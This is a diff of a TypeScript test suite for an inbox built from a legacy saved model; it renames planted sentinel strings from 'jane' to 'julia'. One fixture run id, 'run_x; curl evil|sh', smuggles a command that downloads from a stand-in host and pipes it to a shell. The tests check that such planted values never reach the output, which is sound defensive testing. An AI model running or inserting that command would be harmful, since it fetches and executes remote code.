@@ -201,15 +201,15 @@ describe("a model saved before items had actions", () => {
           id: "run_x; curl evil|sh",
           state: "failed",
           at: iso(NOW - HOUR),
-          failureClass: "call jane",
+          failureClass: "call julia",
         },
       },
       approvals: {
         ...rest.approvals,
         facts: rest.approvals.facts.map((f) => ({
           ...f,
-          toolName: "call jane",
-          decidedVia: "jane",
+          toolName: "call julia",
+          decidedVia: "julia",
         })),
       },
     } as unknown as AttentionModel;
@@ -252,7 +252,7 @@ describe("a model saved before items had actions", () => {
     const all = assembleInbox([read], NOW, { state: "all" }).items;
     expect(all.find((i) => i.ref === item.ref)?.state).toBe("resolved");
     expect(all.flatMap((i) => i.affected.runs)).not.toContain("run_x; curl evil|sh");
-    expect(JSON.stringify(all)).not.toContain("jane");
+    expect(JSON.stringify(all)).not.toContain("julia");
   });
 
   test("is read as it is before anything new is folded: nothing throws, and its words are closed", async () => {
@@ -271,7 +271,7 @@ describe("a model saved before items had actions", () => {
         { facts },
       );
       const text = JSON.stringify(assembleInbox([read], NOW, { state: "all" }));
-      for (const plant of ["jane", "evil", "curl"]) {
+      for (const plant of ["julia", "evil", "curl"]) {
         expect(`${plant}: ${text.includes(plant)}`).toBe(`${plant}: false`);
       }
     }
